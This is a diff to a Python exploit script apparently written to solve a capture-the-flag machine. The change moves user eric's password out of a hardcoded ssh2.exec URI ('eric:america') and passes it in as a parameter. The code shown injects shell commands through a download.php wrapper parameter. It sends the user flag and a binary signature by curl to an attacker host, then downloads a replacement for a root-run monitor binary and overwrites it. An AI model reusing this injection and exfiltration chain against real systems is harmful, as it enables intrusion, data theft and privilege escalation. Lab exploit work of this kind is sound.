@@ -98,10 +98,10 @@ def check(stage, value):
         raise RuntimeError(stage + " Flag did not match immutable release manifest")
     print("PASS " + stage + ": exact Flag obtained through player path")
 
-def preview(client, host, command):
+def preview(client, host, command, eric_password):
     # download.php appends its selected file path to the wrapper URI. A shell
     # command separator keeps that suffix from changing the intended command.
-    uri = "ssh2.exec://eric:america@127.0.0.1/" + urllib.parse.quote(
+    uri = "ssh2.exec://eric:" + urllib.parse.quote(eric_password, safe="") + "@127.0.0.1/" + urllib.parse.quote(
         command + ";", safe="/:@"
     )
     query = "id=54&show=true&format=" + uri
@@ -222,7 +222,7 @@ def main():
     preview(admin, host,
         "curl -fsS -X POST --data-urlencode stage=user "
         "--data-urlencode value=\"$(cat /home/eric/user.txt)\" "
-        "http://" + ATTACKER + ":" + str(PORT) + "/result")
+        "http://" + ATTACKER + ":" + str(PORT) + "/result", creds["eric"])
     user_value = wait_result("user")
     check("user", user_value)
     print("PASS HTTP preview triggered native SSH2 command execution as eric")
@@ -234,7 +234,7 @@ def main():
         "objcopy --dump-section .text_sig=/tmp/era-player.sig "
         "/opt/AV/periodic-checks/monitor && "
         "curl -fsS --data-binary @/tmp/era-player.sig "
-        "http://" + ATTACKER + ":" + str(PORT) + "/signature")
+        "http://" + ATTACKER + ":" + str(PORT) + "/signature", creds["eric"])
     deadline = time.time() + 20
     while time.time() < deadline and not SIGNATURE:
         time.sleep(.2)
@@ -249,7 +249,7 @@ def main():
     preview(admin, host,
         "curl -fsS http://" + ATTACKER + ":" + str(PORT) +
         "/monitor -o /tmp/era-player-monitor && "
-        "cat /tmp/era-player-monitor > /opt/AV/periodic-checks/monitor")
+        "cat /tmp/era-player-monitor > /opt/AV/periodic-checks/monitor", creds["eric"])
     print("PASS recovered administrator session triggered signed-monitor replacement")
 
     deadline = time.time() + 150
